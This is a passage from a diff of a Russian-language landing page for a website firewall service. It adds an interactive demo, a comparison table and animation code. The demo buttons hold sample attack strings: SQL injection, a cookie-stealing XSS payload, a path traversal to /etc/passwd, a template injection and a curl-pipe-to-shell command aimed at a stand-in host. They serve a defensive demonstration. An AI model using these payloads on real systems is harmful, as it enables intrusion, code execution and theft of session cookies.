@@ -4,28 +4,35 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Aegis Щит — защита сайта от взлома</title>
-<meta name="description" content="Защита сайта от взлома за 9 900 ₸ в месяц: подключение за 15 минут сменой DNS, тревоги в Telegram и отчёт каждый месяц. Первая неделя бесплатно.">
+<meta name="description" content="Защита сайта от взлома за 9 900 ₸ в месяц: подключение за 15 минут сменой DNS, тревоги в Telegram и отчёт каждый месяц. Попробуйте взломать демо прямо на странице.">
 <meta property="og:title" content="Aegis Щит — ваш сайт под охраной. Даже ночью.">
-<meta property="og:description" content="Защита от взлома для сайтов на WordPress и 1С-Битрикс. Подключение за 15 минут, первая неделя бесплатно.">
+<meta property="og:description" content="Защита от взлома для сайтов на WordPress и 1С-Битрикс. Попробуйте атаковать настоящий движок прямо на странице.">
 <meta property="og:type" content="website">
+<meta property="og:image" content="https://facei7505-droid.github.io/Aegis/shield/og.jpg">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
 <meta name="theme-color" content="#060607">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 26 30'%3E%3Cpath d='M13 1.5 24 5.6v8.6c0 7-4.6 12.2-11 14.3C6.6 26.4 2 21.2 2 14.2V5.6L13 1.5Z' fill='%23F2312B'/%3E%3C/svg%3E">
 <style>
 /*
 VOICE   A security vendor at its most reduced: black, one red, very large type, a lot of air.
-IDEA    Red silk: a bundle of light threads that twists across the dark, like traffic held in a shield.
-PICTURE The threads fill the first screen and return behind the final call; one console shows a night.
+IDEA    Red silk is traffic: threads carry pulses towards a shield line; red ones break on it, white ones pass.
+PICTURE The traffic fills the first screen and bends away from the cursor; a live terminal lets a visitor attack the real engine.
 COLOUR  black #060607, panel #101012, line #222226, red #F2312B (bright #FF5A4C, deep #5A0D0A), white #F5F5F7, grey #8E8E96.
-TYPE    Geologica throughout; Tektur only on the console readouts.
+TYPE    Geologica throughout; Tektur on console readouts; the system monospace only where code is typed.
 */
 @font-face{font-family:"Geologica";src:url("fonts/geologica.woff") format("woff");font-weight:100 900;font-display:swap}
 @font-face{font-family:"Tektur";src:url("fonts/tektur.woff") format("woff");font-weight:400 900;font-display:swap}
-:root{--bg:#060607;--panel:#101012;--line:#222226;--red:#F2312B;--red-hi:#FF5A4C;--red-lo:#5A0D0A;
-  --ink:#F5F5F7;--grey:#8E8E96;--dim:#5F5F67;--wrap:1240px;--gut:clamp(20px,4vw,56px);color-scheme:dark}
+:root{--bg:#060607;--panel:#101012;--panel2:#141417;--line:#222226;--red:#F2312B;--red-hi:#FF5A4C;--red-lo:#5A0D0A;
+  --ink:#F5F5F7;--grey:#8E8E96;--dim:#5F5F67;--ok:#E8E8EC;--wrap:1240px;--gut:clamp(20px,4vw,56px);
+  --mono:ui-monospace,"SF Mono","Cascadia Mono",Menlo,Consolas,monospace;color-scheme:dark}
 *{box-sizing:border-box;min-width:0}
 html{scroll-behavior:smooth;-webkit-text-size-adjust:100%}
 body{margin:0;background:var(--bg);color:var(--ink);font:400 17px/1.6 "Geologica",system-ui,-apple-system,"Segoe UI",sans-serif;-webkit-font-smoothing:antialiased;overflow-x:clip}
 a{color:inherit}
 h1,h2,h3,p{margin:0}
+button{font:inherit;color:inherit}
 .wrap{max-width:var(--wrap);margin:0 auto;padding-inline:var(--gut)}
 .read{font-family:"Tektur",ui-monospace,monospace;font-variant-numeric:tabular-nums}
 :focus-visible{outline:2px solid var(--red-hi);outline-offset:3px;border-radius:4px}
@@ -54,22 +61,72 @@ section{padding-block:clamp(96px,12vw,168px)}
 .menu a:hover{color:var(--ink)}
 .bar .btn{min-height:42px;padding:0 20px;font-size:14.5px}
 
+/* hero: traffic in red silk */
 .hero{position:relative;min-height:100svh;display:flex;flex-direction:column;justify-content:flex-end;isolation:isolate;overflow:hidden;
-  background:radial-gradient(45% 55% at 82% 46%,rgba(242,49,43,.22),transparent 70%),radial-gradient(30% 30% at 80% 48%,rgba(255,90,76,.12),transparent 70%)}
-.silk{position:absolute;inset:0;width:100%;height:100%;z-index:-2;display:block}
+  background:radial-gradient(45% 55% at 82% 46%,rgba(242,49,43,.20),transparent 70%)}
+.silk,.silk-glow{position:absolute;inset:0;width:100%;height:100%;display:block;pointer-events:none}
+.silk{z-index:-2}
+.silk-glow{z-index:-3;filter:blur(9px) saturate(1.2);opacity:.9}
 .hero::before{content:"";position:absolute;inset:0;z-index:-1;pointer-events:none;
   background:linear-gradient(180deg,rgba(6,6,7,.55) 0%,rgba(6,6,7,0) 30%,rgba(6,6,7,0) 55%,var(--bg) 100%),
              radial-gradient(70% 60% at 12% 70%,rgba(6,6,7,.85),transparent 70%)}
-.grain{position:absolute;inset:0;z-index:-1;pointer-events:none;opacity:.09;mix-blend-mode:overlay;
+.grain{position:absolute;inset:0;z-index:-1;pointer-events:none;opacity:.08;mix-blend-mode:overlay;
   background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='160' height='160'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='.9' numOctaves='3' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)'/%3E%3C/svg%3E")}
+.hero>.wrap{width:100%}
 .hero-copy{padding-top:132px}
 h1{font-weight:650;font-size:clamp(50px,8.6vw,132px);line-height:.92;letter-spacing:-.055em;max-width:9.5em;text-wrap:balance}
-.lede{margin-top:30px;max-width:30em;font-size:clamp(17px,1.5vw,20px);color:rgba(245,245,247,.72)}
+.lede{margin-top:30px;max-width:30em;font-size:clamp(17px,1.5vw,20px);color:rgba(245,245,247,.74)}
 .actions{display:flex;flex-wrap:wrap;gap:12px;margin-top:38px}
-.stats{display:grid;grid-template-columns:repeat(4,1fr);gap:24px;margin-top:clamp(56px,9vh,104px);padding-block:28px 40px;border-top:1px solid rgba(255,255,255,.1)}
+.legend{display:flex;gap:22px;margin-top:22px;font-size:13.5px;color:var(--grey)}
+.legend span{display:inline-flex;align-items:center;gap:8px}
+.legend i{width:16px;height:2px;border-radius:1px;background:var(--ok);box-shadow:0 0 8px rgba(255,255,255,.6)}
+.legend .bad i{background:var(--red-hi);box-shadow:0 0 8px rgba(255,90,76,.9)}
+.stats{display:grid;grid-template-columns:repeat(4,1fr);gap:24px;margin-top:clamp(48px,8vh,96px);padding-block:28px 40px;border-top:1px solid rgba(255,255,255,.1)}
 .stat b{display:block;font-size:clamp(28px,3vw,40px);line-height:1;font-weight:600;letter-spacing:-.03em;white-space:nowrap}
 .stat span{display:block;margin-top:10px;font-size:14.5px;color:var(--grey);max-width:15em}
 
+/* try to break in */
+.try{background:linear-gradient(180deg,var(--bg),#0B0708 50%,var(--bg))}
+.try-grid{display:grid;grid-template-columns:minmax(0,.9fr) minmax(0,1.1fr);gap:clamp(40px,6vw,96px);align-items:center}
+.chips{display:flex;flex-wrap:wrap;gap:8px;margin-top:32px}
+.chip{border:0;cursor:pointer;padding:9px 15px;border-radius:999px;font-size:14.5px;background:rgba(255,255,255,.06);color:#D6D6DC;transition:background-color .2s,color .2s}
+.chip:hover{background:rgba(255,255,255,.12);color:var(--ink)}
+.chip.good{box-shadow:inset 0 0 0 1px rgba(255,255,255,.14);background:transparent}
+.chip[aria-pressed="true"]{background:var(--red);color:#fff}
+.try .fine{margin-top:22px;font-size:14px;color:var(--dim);max-width:34em}
+.term{border-radius:20px;background:var(--panel);box-shadow:0 0 0 1px var(--line),0 80px 140px -70px rgba(242,49,43,.55);overflow:hidden}
+.term-bar{display:flex;align-items:center;justify-content:space-between;gap:12px;padding:14px 18px;border-bottom:1px solid var(--line);font-size:13.5px;color:var(--grey)}
+.term-bar .url{font-family:var(--mono);font-size:13px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.engine{display:inline-flex;align-items:center;gap:8px;white-space:nowrap}
+.engine i{width:7px;height:7px;border-radius:50%;background:var(--dim)}
+.engine[data-s="ready"] i{background:#3BD671;box-shadow:0 0 0 3px rgba(59,214,113,.18)}
+.engine[data-s="loading"] i{background:var(--red-hi);animation:blink 1s ease-in-out infinite}
+@keyframes blink{50%{opacity:.25}}
+.probe{display:block;width:100%;min-height:118px;resize:vertical;border:0;margin:0;padding:20px 20px 16px;background:transparent;color:var(--ink);
+  font:500 17px/1.5 var(--mono);caret-color:var(--red-hi)}
+.probe:focus{outline:none;background:rgba(255,255,255,.02)}
+.probe::placeholder{color:#55555C}
+.verdict{border-top:1px solid var(--line);padding:20px 20px 22px;min-height:206px;transition:background-color .3s}
+.verdict[data-s="bad"]{background:linear-gradient(180deg,rgba(242,49,43,.14),transparent 85%)}
+.v-head{display:flex;align-items:baseline;justify-content:space-between;gap:16px}
+.v-word{font-size:clamp(26px,3vw,34px);line-height:1.1;font-weight:650;letter-spacing:-.03em}
+.verdict[data-s="bad"] .v-word{color:var(--red-hi)}
+.verdict[data-s="idle"] .v-word,.verdict[data-s="wait"] .v-word{color:var(--dim)}
+.v-ms{font-size:13px;color:var(--grey);white-space:nowrap}
+.v-why{margin-top:8px;font-size:15.5px;color:#C2C2C8;min-height:25px}
+.meter{position:relative;height:6px;border-radius:3px;background:#1E1E22;margin-top:20px}
+.meter i{position:absolute;inset:0 auto 0 0;width:0;border-radius:3px;background:linear-gradient(90deg,#6B6B73,var(--ok));transition:width .35s cubic-bezier(.2,.8,.2,1)}
+.verdict[data-s="bad"] .meter i{background:linear-gradient(90deg,var(--red-lo),var(--red-hi))}
+.meter b{position:absolute;left:80%;top:-6px;bottom:-6px;width:2px;background:var(--grey);border-radius:1px}
+.meter-cap{position:relative;height:18px;margin-top:8px;font-size:12.5px;color:var(--dim)}
+.meter-cap span{position:absolute;left:0;white-space:nowrap}
+.meter-cap span:last-child{left:80%;transform:translateX(-50%)}
+.signals{display:flex;flex-wrap:wrap;gap:6px;margin:16px 0 0;padding:0;list-style:none}
+.signals li{font:500 12.5px/1 var(--mono);padding:6px 9px;border-radius:6px;background:#1A1A1E;color:#C9C9CF}
+.verdict[data-s="bad"] .signals li{background:rgba(242,49,43,.14);color:#FFC2BC}
+.run{margin-top:10px;background:none;border:0;padding:0;color:var(--red-hi);font-size:15px;cursor:pointer;text-decoration:underline;text-underline-offset:3px}
+
+/* night */
 .night-grid{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:clamp(40px,6vw,96px);align-items:center}
 .watch{margin:0;padding:24px;border-radius:20px;background:var(--panel);box-shadow:0 0 0 1px var(--line),0 60px 120px -60px rgba(242,49,43,.45)}
 .watch-top{display:flex;align-items:flex-end;justify-content:space-between;gap:16px;padding:0 4px 18px}
@@ -87,7 +144,7 @@ h1{font-weight:650;font-size:clamp(50px,8.6vw,132px);line-height:.92;letter-spac
 .watch-foot{display:flex;align-items:center;justify-content:space-between;gap:12px;padding:14px 4px 0;margin-top:8px;border-top:1px solid var(--line);font-size:14px;color:var(--grey)}
 .watch-foot span{white-space:nowrap}
 .watch-foot strong{font-size:22px;color:var(--ink);font-weight:600;margin-left:6px}
-.again{background:none;border:0;padding:6px 0;color:var(--grey);font:inherit;font-size:14px;cursor:pointer;text-decoration:underline;text-underline-offset:3px;opacity:0;pointer-events:none;transition:opacity .4s}
+.again{background:none;border:0;padding:6px 0;color:var(--grey);font-size:14px;cursor:pointer;text-decoration:underline;text-underline-offset:3px;opacity:0;pointer-events:none;transition:opacity .4s}
 .watch.done .again{opacity:1;pointer-events:auto}
 .morning{margin-top:14px;display:grid;grid-template-columns:34px 1fr;gap:10px;align-items:end;opacity:0;transform:translateY(10px);transition:opacity .6s .2s,transform .6s .2s}
 .watch.done .morning{opacity:1;transform:none}
@@ -96,6 +153,23 @@ h1{font-weight:650;font-size:clamp(50px,8.6vw,132px);line-height:.92;letter-spac
 .bubble{background:#1E1E22;border-radius:16px 16px 16px 5px;padding:11px 14px 9px;font-size:15px;line-height:1.45}
 .bubble small{display:block;font-size:12.5px;color:var(--red-hi);font-weight:600}
 .bubble .when{display:block;text-align:right;font-size:12px;color:var(--dim)}
+
+/* compare */
+.cmp-wrap{margin-top:64px;overflow-x:auto;-webkit-overflow-scrolling:touch;border-radius:20px;box-shadow:inset 0 0 0 1px var(--line)}
+.cmp{width:100%;min-width:760px;border-collapse:collapse;font-size:15.5px}
+.cmp th,.cmp td{padding:18px 22px;text-align:left;vertical-align:top;border-bottom:1px solid var(--line)}
+.cmp tr:last-child td,.cmp tr:last-child th{border-bottom:0}
+.cmp thead th{font-size:15px;font-weight:600;color:var(--grey);padding-top:24px}
+.cmp thead th.us{color:var(--ink)}
+.cmp tbody th{font-weight:500;color:#D6D6DC;width:34%}
+.cmp .us{background:linear-gradient(180deg,rgba(242,49,43,.13),rgba(242,49,43,.05));color:var(--ink)}
+.cmp td{color:var(--grey)}
+.y,.n{display:inline-flex;align-items:center;gap:8px}
+.y::before,.n::before{content:"";flex:none;width:16px;height:16px;border-radius:50%}
+.y::before{background:var(--red) url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 16 16'%3E%3Cpath d='m4.5 8.2 2.3 2.3 4.7-5' fill='none' stroke='white' stroke-width='1.8' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E") center/16px no-repeat}
+.n::before{box-shadow:inset 0 0 0 1.5px #3A3A42}
+.cmp td:not(.us) .y::before{background-color:#3A3A42}
+.cmp-note{margin-top:20px;font-size:14.5px;color:var(--grey);max-width:52em}
 
 .grid3{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:56px clamp(32px,4vw,64px);margin-top:64px}
 .grid3 p{color:var(--grey);font-size:16px}
@@ -157,7 +231,6 @@ h1{font-weight:650;font-size:clamp(50px,8.6vw,132px);line-height:.92;letter-spac
 .faq details p{padding:0 0 26px;color:var(--grey);max-width:46em}
 
 .call{position:relative;isolation:isolate;overflow:hidden}
-.call .silk{opacity:.85}
 .call::before{content:"";position:absolute;inset:0;z-index:-1;pointer-events:none;background:linear-gradient(180deg,var(--bg) 0%,rgba(6,6,7,.2) 45%,rgba(6,6,7,.6) 100%)}
 .call .wrap{padding-block:clamp(120px,16vw,220px) 40px}
 .check{display:flex;gap:10px;margin-top:40px;max-width:620px}
@@ -175,7 +248,7 @@ footer a:hover{color:var(--ink)}
 @media (max-width:1000px){
   .menu{display:none}
   .stats{grid-template-columns:1fr 1fr;row-gap:28px}
-  .night-grid,.proof{grid-template-columns:1fr}
+  .try-grid,.night-grid,.proof{grid-template-columns:1fr}
   .grid3{grid-template-columns:1fr 1fr}
   .steps{grid-template-columns:1fr 1fr;row-gap:44px}
   .plans{grid-template-columns:1fr;max-width:560px}
@@ -183,8 +256,9 @@ footer a:hover{color:var(--ink)}
 @media (max-width:620px){
   body{font-size:16.5px}
   .bar .btn{display:none}
-  .hero-copy{padding-top:120px}
+  .hero-copy{padding-top:116px}
   .actions .btn{flex:1 1 100%}
+  .legend{display:none}
   .grid3,.steps{grid-template-columns:1fr}
   .grid3{row-gap:44px}
   .log{min-height:0}
@@ -193,6 +267,18 @@ footer a:hover{color:var(--ink)}
   .results b{font-size:30px}
   .check{flex-direction:column}
   .check input{flex:none;width:100%}
+  .probe{font-size:16px}
+  .term-bar .url{display:none}
+  .cmp-wrap{overflow:visible;box-shadow:none;border-radius:0;margin-top:40px}
+  .cmp{min-width:0}
+  .cmp thead{display:none}
+  .cmp tr{display:grid;gap:8px;padding:20px 0;border-bottom:1px solid var(--line)}
+  .cmp th,.cmp td{display:block;padding:0;border:0}
+  .cmp tbody th{width:auto;font-size:16.5px;color:var(--ink);margin-bottom:4px}
+  .cmp td{display:grid;grid-template-columns:104px 1fr;gap:12px;font-size:15px}
+  .cmp td::before{content:attr(data-l);color:var(--dim);font-size:13.5px;padding-top:1px}
+  .cmp td.us{background:none;color:var(--ink)}
+  .cmp td.us::before{color:var(--red-hi)}
 }
 @media (prefers-reduced-motion:reduce){*,*::before,*::after{transition:none!important;animation:none!important}html{scroll-behavior:auto}}
 </style>
@@ -206,7 +292,7 @@ footer a:hover{color:var(--ink)}
       Aegis Щит
     </a>
     <nav class="menu" aria-label="Разделы">
-      <a href="#night">Как работает</a><a href="#how">Подключение</a><a href="#proof">Проверено</a><a href="#prices">Цены</a><a href="#faq">Вопросы</a>
+      <a href="#try">Попробовать</a><a href="#compare">Сравнение</a><a href="#how">Подключение</a><a href="#prices">Цены</a><a href="#faq">Вопросы</a>
     </nav>
     <a class="btn btn-red js-contact" href="https://t.me/makakke4">Проверить сайт</a>
   </div>
@@ -214,25 +300,59 @@ footer a:hover{color:var(--ink)}
 
 <main id="top">
 <div class="hero">
-  <canvas class="silk" aria-hidden="true"></canvas>
+  <canvas class="silk-glow" aria-hidden="true"></canvas>
+  <canvas class="silk" aria-hidden="true" data-traffic></canvas>
   <div class="grain" aria-hidden="true"></div>
   <div class="wrap">
     <div class="hero-copy">
       <h1>Ваш сайт под охраной. Даже ночью.</h1>
       <p class="lede">Останавливаем взломы, подбор паролей и ботов до того, как они дойдут до сайта. Подключение за 15 минут, код сайта не трогаем.</p>
       <div class="actions">
-        <a class="btn btn-red js-contact" href="https://t.me/makakke4">Бесплатно проверить сайт</a>
-        <a class="btn btn-ghost" href="#prices">Тарифы от 9&nbsp;900&nbsp;₸</a>
+        <a class="btn btn-red" href="#try">Попробовать взломать</a>
+        <a class="btn btn-ghost js-contact" href="https://t.me/makakke4">Бесплатно проверить мой сайт</a>
       </div>
+      <p class="legend" aria-hidden="true"><span><i></i>посетители проходят</span><span class="bad"><i></i>атаки разбиваются о щит</span></p>
     </div>
     <div class="stats">
       <div class="stat"><b>0</b><span>ложных блокировок на настоящих WordPress и Битриксе</span></div>
       <div class="stat"><b>123&nbsp;000</b><span>запросов в открытом сравнении с OWASP CRS</span></div>
       <div class="stat"><b>15&nbsp;минут</b><span>на подключение, без программиста</span></div>
-      <div class="stat"><b>7&nbsp;дней</b><span>бесплатно, в режиме наблюдения</span></div>
+      <div class="stat"><b>от 9&nbsp;900&nbsp;₸</b><span>в месяц, первая неделя бесплатно</span></div>
     </div>
   </div>
 </div>
+
+<section id="try" class="try">
+  <div class="wrap try-grid">
+    <div>
+      <h2>Попробуйте взломать. Прямо здесь.</h2>
+      <p class="intro">Впишите что угодно, как в поиск на сайте. Проверяет настоящий код распознавания атак Щита — он запущен в вашем браузере, ничего никуда не отправляется.</p>
+      <div class="chips" role="group" aria-label="Примеры запросов">
+        <button class="chip" type="button" data-v="' OR 1=1 --">SQL-инъекция</button>
+        <button class="chip" type="button" data-v="<img src=x onerror=alert(document.cookie)>">Кража cookie</button>
+        <button class="chip" type="button" data-v="../../../../etc/passwd">Чтение файлов</button>
+        <button class="chip" type="button" data-v="; curl http://evil.example/x.sh | sh">Запуск команды</button>
+        <button class="chip" type="button" data-v="{{7*7}}">Шаблон</button>
+        <button class="chip good" type="button" data-v="диван угловой, Шымкент">Обычный поиск</button>
+        <button class="chip good" type="button" data-v="Магазин O'Neill — скидки 20% & доставка">Текст с кавычкой</button>
+      </div>
+      <p class="fine">На сервере Щит работает ещё и с нативным анализатором libinjection, которого нет в браузере, — там он видит больше.</p>
+    </div>
+    <div class="term">
+      <div class="term-bar"><span class="url">romashka.kz/search?q=</span><span class="engine" data-s="idle" role="status"><i></i><span>Движок не загружен</span></span></div>
+      <label class="sr" for="probe">Что отправить на сайт</label>
+      <textarea id="probe" class="probe" spellcheck="false" autocomplete="off" autocapitalize="off" placeholder="' OR 1=1 --"></textarea>
+      <div class="verdict" data-s="idle" aria-live="polite">
+        <div class="v-head"><b class="v-word">Ждём запрос</b><span class="v-ms read"></span></div>
+        <p class="v-why">Выберите пример слева или впишите свой.</p>
+        <div class="meter" aria-hidden="true"><i></i><b></b></div>
+        <div class="meter-cap" aria-hidden="true"><span>опасность</span><span>порог блокировки</span></div>
+        <ul class="signals"></ul>
+        <button class="run" type="button" hidden>Запустить движок (около 7 МБ)</button>
+      </div>
+    </div>
+  </div>
+</section>
 
 <section id="night">
   <div class="wrap night-grid">
@@ -264,6 +384,30 @@ footer a:hover{color:var(--ink)}
         <p class="bubble"><small>Aegis Щит</small>Доброе утро! За ночь отбито 214 атак, сайт работал без перерыва.<span class="when read">07:00</span></p>
       </div>
     </figure>
+  </div>
+</section>
+
+<section id="compare">
+  <div class="wrap">
+    <h2>Чем Щит отличается от бесплатных вариантов</h2>
+    <p class="intro">Бесплатные инструменты хороши, но их нужно уметь настроить, и они не знают вашу CMS. Щит — это настроенная защита и человек на связи.</p>
+    <div class="cmp-wrap">
+      <table class="cmp">
+        <thead><tr><th scope="col"><span class="sr">Возможность</span></th><th scope="col" class="us">Aegis Щит</th><th scope="col">Облачный WAF, бесплатный тариф</th><th scope="col">Плагин безопасности, бесплатная версия</th></tr></thead>
+        <tbody>
+          <tr><th scope="row">Атаки останавливаются до сайта</th><td class="us"><span class="y">Да</span></td><td><span class="y">Да</span></td><td><span class="n">Нет, работает внутри сайта</span></td></tr>
+          <tr><th scope="row">Знает слабые места 1С-Битрикс и WordPress</th><td class="us"><span class="y">Да, правила под каждую CMS</span></td><td>Общие правила</td><td>Только WordPress</td></tr>
+          <tr><th scope="row">Новые правила</th><td class="us"><span class="y">Сразу</span></td><td>Урезанный набор</td><td>С задержкой 30 дней</td></tr>
+          <tr><th scope="row">Видит ошибку базы в ответе сайта и закрывает поле</th><td class="us"><span class="y">Да</span></td><td><span class="n">Нет</span></td><td><span class="n">Нет</span></td></tr>
+          <tr><th scope="row">Закрывает обход через IP сервера</th><td class="us"><span class="y">Модуль для CMS</span></td><td>Настраивается вручную</td><td><span class="n">Нет</span></td></tr>
+          <tr><th scope="row">Тревоги в Telegram, отчёт на русском</th><td class="us"><span class="y">Да</span></td><td><span class="n">Нет</span></td><td>Письма на английском</td></tr>
+          <tr><th scope="row">Объёмный DDoS</th><td class="us">Вместе с облачным WAF</td><td><span class="y">Да</span></td><td><span class="n">Нет</span></td></tr>
+          <tr><th scope="row">Кто ответит, если что-то не так</th><td class="us"><span class="y">Человек в Telegram</span></td><td>Форум</td><td>Форум</td></tr>
+          <tr><th scope="row">Цена</th><td class="us">от 9&nbsp;900&nbsp;₸ в месяц</td><td>Бесплатно</td><td>Бесплатно</td></tr>
+        </tbody>
+      </table>
+    </div>
+    <p class="cmp-note">Это не «или-или»: бесплатный облачный WAF мы ставим перед Щитом, и они работают вместе. Сравнение — по публичным описаниям бесплатных тарифов на ноябрь 2026 года.</p>
   </div>
 </section>
 
@@ -369,10 +513,10 @@ footer a:hover{color:var(--ink)}
       <details><summary>А если защита сломает мой сайт?</summary><p>Первую неделю защита только наблюдает. Потом в Telegram есть команда /pause: блокировки выключаются за секунду, атаки продолжают записываться. На настоящих WordPress и Битриксе обычная работа админа и покупателей прошла без единой ложной блокировки.</p></details>
       <details><summary>Вы будете видеть данные моих клиентов?</summary><p>Сохраняются только сведения об атаках. Пароли, номера карт, телефоны и почта маскируются ещё до записи, через 90 дней всё удаляется. Сервер защиты — в Казахстане, условия хранения фиксируем в договоре.</p></details>
       <details><summary>Что будет, если ваш сервер упадёт?</summary><p>Мы ставим короткое время жизни DNS-записи и держим отдельного сторожа: если что-то случится, трафик за 5 минут вернётся прямо на ваш сайт.</p></details>
-      <details><summary>А от DDoS-атаки защитит?</summary><p>От большого потока один сервер не спасёт: он забивается раньше, чем любая программа увидит запрос. Поэтому перед Щитом мы ставим бесплатный Cloudflare. Он принимает удар, а Щит за ним отбивает перебор паролей, ботов и взломы и по-прежнему видит настоящий адрес посетителя.</p></details>
+      <details><summary>А от DDoS-атаки защитит?</summary><p>От большого потока один сервер не спасёт: он забивается раньше, чем любая программа увидит запрос. Поэтому перед Щитом мы ставим бесплатный облачный WAF. Он принимает удар, а Щит за ним отбивает перебор паролей, ботов и взломы и по-прежнему видит настоящий адрес посетителя.</p></details>
+      <details><summary>Демо на странице — это по-настоящему?</summary><p>Да: это тот же код распознавания атак, что работает в Щите, собранный для браузера. Он проверяет только то, что вы вписали, и ничего не отправляет. На сервере к нему добавляется нативный анализатор libinjection, проверка ответов сайта и ограничения по скорости.</p></details>
       <details><summary>Нужен доступ к хостингу или коду?</summary><p>Нет, только смена A-записи домена. Для сайтов на своём сервере дополнительно советуем закрыть прямой доступ к нему — подскажем как.</p></details>
       <details><summary>У меня Tilda. Мне это нужно?</summary><p>Скорее нет: сервером и обновлениями Tilda занимается сама платформа. Включите двухфакторный вход в аккаунт — это главное.</p></details>
-      <details><summary>Чем это лучше бесплатного плагина?</summary><p>Плагин работает внутри сайта: если сайт уже взломан или плагин устарел, он не поможет. Щит стоит перед сайтом и закрывает известные дыры, даже если CMS давно не обновлялась.</p></details>
     </div>
   </div>
 </section>
@@ -404,62 +548,212 @@ footer a:hover{color:var(--ink)}
   for (const a of document.querySelectorAll(".js-contact")) { a.href = link; a.target = "_blank"; a.rel = "noopener"; }
   const still = matchMedia("(prefers-reduced-motion: reduce)").matches;
 
-  /* nav gets a backdrop once the silk is behind us */
   const top = document.querySelector(".top");
   const onScroll = () => top.classList.toggle("solid", scrollY > innerHeight * .6);
   addEventListener("scroll", onScroll, {passive: true}); onScroll();
 
-  /* red silk: a bundle of threads that twists as it crosses the screen */
-  function silk(canvas, calm) {
+  /* ---------- red silk; in the hero it carries traffic to a shield line ---------- */
+  function silk(canvas, {calm = false, traffic = false, glow = null} = {}) {
     const ctx = canvas.getContext("2d");
-    let W = 0, H = 0, t = 1.7, raf = 0, visible = true;
-    const N = calm ? 42 : 64;
+    const gctx = glow && glow.getContext("2d");
+    let W = 0, H = 0, N = 0, step = 8, t = 1.7, raf = 0, last = 0, visible = true, fade = still ? 1 : 0;
+    const mouse = {x: -1e4, y: -1e4, s: 0, on: false}, aim = {x: -1e4, y: -1e4};
+    const pulses = [], sparks = [], flashes = [];
+    let plane = 0, spawn = 0;
+
+    function yAt(i, x) {
+      const u = i / (N - 1) - .5, k = x / W;
+      const cy = H * (calm ? .58 : .42), spread = Math.min(H * .30, 300);
+      const twist = Math.cos(k * 4.2 + t * .35 + .6);
+      const wave = Math.sin(k * 2.6 - t * .22) * spread * .55 + Math.sin(k * 7.3 + t * .4 + u * 2) * 14;
+      let y = cy + wave + u * spread * twist * (.25 + k * 1.15) - k * H * (calm ? .05 : .16);
+      if (mouse.s > .01) {                       // threads bend away from the cursor
+        const dx = x - mouse.x, dy = y - mouse.y, d = Math.hypot(dx, dy), R = 170;
+        if (d < R) y += (dy / (d || 1)) * (R - d) * .6 * mouse.s;
+      }
+      return y;
+    }
+
+    function threads() {
+      for (let i = 0; i < N; i++) {
+        const u = i / (N - 1) - .5, edge = 1 - Math.abs(u) * 1.6, bright = i % 9 === 4;
+        ctx.beginPath();
+        for (let x = -20; x <= W + 20; x += step) x === -20 ? ctx.moveTo(x, yAt(i, x)) : ctx.lineTo(x, yAt(i, x));
+        const a = Math.max(.04, edge) * (calm ? .34 : .5) * (W < 700 ? .6 : 1) * fade;
+        ctx.strokeStyle = bright ? `rgba(255,160,140,${a + .12 * fade})` : `rgba(242,49,43,${a})`;
+        ctx.lineWidth = bright ? 1.4 : 1;
+        ctx.stroke();
+      }
+    }
+
+    function shieldLine() {
+      const top = yAt(0, plane), bottom = yAt(N - 1, plane);
+      const y0 = Math.min(top, bottom) - 70, y1 = Math.max(top, bottom) + 70;
+      const g = ctx.createLinearGradient(0, y0, 0, y1);
+      g.addColorStop(0, "rgba(255,90,76,0)"); g.addColorStop(.5, `rgba(255,120,100,${.55 * fade})`); g.addColorStop(1, "rgba(255,90,76,0)");
+      ctx.fillStyle = g; ctx.fillRect(plane - 1, y0, 2, y1 - y0);
+      for (const f of flashes) {
+        const r = 46 * (1 - f.life * .4), gr = ctx.createRadialGradient(plane, f.y, 0, plane, f.y, r);
+        gr.addColorStop(0, `rgba(255,140,120,${.75 * f.life})`); gr.addColorStop(1, "rgba(255,90,76,0)");
+        ctx.fillStyle = gr; ctx.fillRect(plane - r, f.y - r, r * 2, r * 2);
+      }
+    }
+
+    function pulse(p) {
+      const head = p.x, tail = p.x - p.len;
+      const g = ctx.createLinearGradient(tail, 0, head, 0);
+      const c = p.bad ? "255,90,76" : "255,244,240";
+      g.addColorStop(0, `rgba(${c},0)`); g.addColorStop(1, `rgba(${c},${p.bad ? .95 : .8})`);
+      ctx.strokeStyle = g; ctx.lineWidth = p.bad ? 2.4 : 1.8;
+      ctx.beginPath();
+      for (let s = 0; s <= 8; s++) { const x = tail + (head - tail) * s / 8; s ? ctx.lineTo(x, yAt(p.i, x)) : ctx.moveTo(x, yAt(p.i, x)); }
+      ctx.stroke();
+      ctx.fillStyle = `rgba(${c},1)`;
+      ctx.beginPath(); ctx.arc(head, yAt(p.i, head), p.bad ? 2.2 : 1.7, 0, 7); ctx.fill();
+    }
+
+    function update(dt) {
+      t += dt * .36;
+      mouse.x += (aim.x - mouse.x) * Math.min(1, dt * 10); mouse.y += (aim.y - mouse.y) * Math.min(1, dt * 10);
+      mouse.s += ((mouse.on ? 1 : 0) - mouse.s) * Math.min(1, dt * 4);
+      fade = Math.min(1, fade + dt * .8);
+      if (!traffic) return;
+      spawn -= dt;
+      if (spawn <= 0) {
+        spawn = W < 700 ? .22 : .11;
+        pulses.push({i: Math.floor(Math.random() * N), x: -40, v: 260 + Math.random() * 220, len: 80 + Math.random() * 90, bad: Math.random() < .36});
+      }
+      for (let n = pulses.length - 1; n >= 0; n--) {
+        const p = pulses[n];
+        p.x += p.v * dt;
+        if (p.bad && p.x >= plane) {           // an attack breaks on the shield
+          const y = yAt(p.i, plane);
+          flashes.push({y, life: 1});
